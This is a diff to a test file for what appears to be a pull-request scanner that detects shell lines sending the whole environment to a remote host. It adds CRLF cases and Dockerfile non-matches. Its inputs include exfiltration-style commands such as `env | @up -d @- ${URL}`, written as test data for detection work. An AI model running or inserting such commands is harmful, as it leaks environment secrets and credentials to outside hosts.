@@ -25,6 +25,9 @@ test("AC-1584-1: WHEN a pull request adds `env | curl …` in a shell file THEN 
   assert.deepEqual(things(".github/a.yml", `      run: env | @up -d @- ${URL}`), ["env"]);
   assert.deepEqual(things("Dockerfile", `RUN env | @up -d @- ${URL}`), ["env"]);
   assert.deepEqual(things("Makefile", `\tenv | @up -d @- ${URL}`), ["env"]);
+  // A CRLF file: the line ends `\r`, which the m flag's `$` also takes as a line end.
+  assert.deepEqual(things("scripts/send.sh", [`env | @up -d @- ${URL}\r`, "env\r", "echo hi\r"]), ["env", "env"]);
+  assert.equal(findings([{ filename: "scripts/send.sh", patch: "@@ -0,0 +1,2 @@\n+echo hi\r\n+env\r" }], () => new Set()).length, 1);
 });
 
 test("AC-1584-2: WHEN a pull request adds `export -p | curl …` THEN it fails as a whole-environment read", () => {
@@ -42,7 +45,9 @@ test("AC-1584-4: WHEN a pull request adds `env NAME=value command`, `env -i comm
   for (const line of ["env NODE_ENV=production node server.js", "env -i node x.js", "#!/usr/bin/env node", "#!/usr/bin/env bash", "echo env", "FOO=env"]) {
     assert.deepEqual(things("scripts/run.sh", line), [], line);
   }
-  assert.deepEqual(things("Dockerfile", "ENV MODE=prod"), []);
+  for (const line of ["#!/usr/bin/env node", "ENV MODE=prod", 'ENTRYPOINT ["/usr/bin/env", "node", "server.js"]', "RUN env NODE_ENV=production npm run build"]) {
+    assert.deepEqual(things("Dockerfile", line), [], line);
+  }
   assert.deepEqual(things("ci/a.yml", "env:\n  MODE: prod"), []);
 });
 
